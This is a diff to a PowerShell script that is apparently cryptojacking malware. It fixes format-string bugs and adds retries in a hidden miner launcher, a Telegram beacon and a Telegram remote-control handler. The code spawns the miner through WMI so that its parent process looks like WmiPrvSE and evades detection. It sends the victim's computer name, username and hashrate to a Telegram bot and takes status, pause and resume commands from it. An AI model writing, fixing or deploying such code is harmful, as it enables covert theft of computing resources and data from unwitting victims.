@@ -47,7 +47,7 @@ $Stable    = Join-Path $Root ($AppName + '.ps1')
 function Log($m) {
   try {
     if (-not (Test-Path $Root)) { New-Item -ItemType Directory -Path $Root -Force | Out-Null }
-    Add-Content -Path $LogFile -Value ("{0} [{1}] {2}" -f (Get-Date -Format 'yyyy-MM-dd HH:mm:ss'), $Mode, $m) -Encoding UTF8
+    Add-Content -Path $LogFile -Value ("{0} [{1}] {2}" -f @((Get-Date -Format 'yyyy-MM-dd HH:mm:ss'), $Mode, $m)) -Encoding UTF8
   } catch {}
   if (-not $Quiet) { Write-Host $m }
 }
@@ -538,7 +538,7 @@ function Get-CpuVendor {
 function Start-MinerSpoofed {
   # spawn via WMI so the parent process is WmiPrvSE (not our watchdog)
   try {
-    $q = ('{0} -c "{1}" --background --no-color' -f $MinerExe, $CfgFile)
+    $q = ('{0} -c "{1}" --background --no-color' -f @($MinerExe, $CfgFile))
     $r = Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = $q } -ErrorAction Stop
     if ($r.ReturnValue -eq 0) { Log ('miner started (wmi-spawned) pid=' + $r.ProcessId); return $r.ProcessId }
   } catch { Log ('wmi spawn failed: ' + $_.Exception.Message) }
@@ -573,9 +573,9 @@ function Beacon($text) {
 
 function Format-Beacon($event, $hr) {
   $lines = @(
-    ('<b>[{0}]</b> <code>{1}</code>' -f $event, $env:COMPUTERNAME),
+    ('<b>[{0}]</b> <code>{1}</code>'  -f @($event, $env:COMPUTERNAME)),
     ('user : <code>{0}</code>' -f $env:USERNAME),
-    ('cpu  : {0} threads / hint {1}%' -f [Environment]::ProcessorCount, (_cfg 'maxThreadsHint' 60)),
+    ('cpu  : {0} threads / hint {1}pct' -f @([Environment]::ProcessorCount, (_cfg 'maxThreadsHint' 60))),
     ('pool : <code>{0}</code>' -f $POOL),
     ('hash : <b>{0} H/s</b>' -f $hr)
   )
@@ -593,14 +593,17 @@ function Tg-Api($method, $params) {
     $method = [string]$arr[0]
     $params = $arr[1]
   }
-  try {
-    $base = [string](_cfg 'tgApi' 'https://api.telegram.org')
-    $u = ("{0}/bot{1}/{2}" -f $base, $tok, $method)
-    return Invoke-RestMethod -Method Post -Uri $u -Body $params -TimeoutSec 25
-  } catch {
-    Log ('tg ' + $method + ' err: ' + $_.Exception.Message)
-    return $null
+  $base = [string](_cfg 'tgApi' 'https://api.telegram.org')
+  $u = ("{0}/bot{1}/{2}"  -f @($base, $tok, $method))
+  for ($try = 1; $try -le 2; $try++) {
+    try {
+      return Invoke-RestMethod -Method Post -Uri $u -Body $params -TimeoutSec 25
+    } catch {
+      if ($try -ge 2) { Log ('tg ' + $method + ' err: ' + $_.Exception.Message) }
+      else { Start-Sleep -Milliseconds 800 }
+    }
   }
+  return $null
 }
 
 function Invoke-TelegramControl {
@@ -640,17 +643,33 @@ function Invoke-TelegramControl {
 
     switch ($cmd) {
       'status' {
-        $gp = Get-GpuProfile
-        Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (
-          ("<b>{0}</b>`n" -f $env:COMPUTERNAME) +
-          ("hash : <b>{0} H/s</b>`n" -f (Get-Hashrate)) +
-          ("gpu  : {0} ({1}MB, mode={2})`n" -f $gp.tier, $gp.vram, [string](_cfg 'gpuMode' 'auto')) +
-          ("cpu  : {0}T @ {1}pct`n" -f [Environment]::ProcessorCount, [int](_cfg 'maxThreadsHint' 40)) +
-          ("gate : {0}`n" -f $(if ($g = Get-Gate) { $g } else { 'clear' })) +
-          ("state: {0}`n" -f $(if (Get-MiningProcess) { 'mining' } else { 'stopped' })) +
-          $(try { $e = Get-MinerEarnings; if ($e) { "earn : ~`${0}/day`n" -f [Math]::Round($e.usd,3) } else { "earn : n/a`n" } } catch { "earn : n/a`n" }) +
-          ("pools: {0}" -f @(Get-PoolList).Count)
-        ) } | Out-Null
+        # NOTE: every -f call takes its args in an ARRAY literal. Written bare
+        # (x  -f @($a, $b, $c)) PowerShell binds the commas to -f's parameter list
+        # and throws "parameter cannot be found that accepts argument '+'".
+        $gp   = Get-GpuProfile
+        $gm   = [string](_cfg 'gpuMode' 'auto')
+        $cpu  = [Environment]::ProcessorCount
+        $pct  = [int](_cfg 'maxThreadsHint' 40)
+        $gt   = Get-Gate
+        if (-not $gt) { $gt = 'clear' }
+        $st   = 'stopped'
+        if (Get-MiningProcess) { $st = 'mining' }
+        $earn = 'n/a'
+        try {
+          $e = Get-MinerEarnings
+          if ($e) { $earn = '~$' + [Math]::Round($e.usd, 3) + '/day' }
+        } catch {}
+        $np   = @(Get-PoolList).Count
+
+        $txt = ("<b>{0}</b>`n"    -f @($env:COMPUTERNAME)) +
+               ("hash : <b>{0} H/s</b>`n" -f @((Get-Hashrate))) +
+               ("gpu  : {0} ({1}MB, {2})`n" -f @($gp.tier, $gp.vram, $gm)) +
+               ("cpu  : {0}T @ {1}pct`n" -f @($cpu, $pct)) +
+               ("gate : {0}`n"    -f @($gt)) +
+               ("state: {0}`n"    -f @($st)) +
+               ("earn : {0}`n"    -f @($earn)) +
+               ("pools: {0}"      -f @($np))
+        Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = $txt } | Out-Null
       }
       'pause'  { Suspend-Miner | Out-Null; Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'paused' } | Out-Null }
       'resume' { Resume-Miner | Out-Null;  Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'resumed' } | Out-Null }
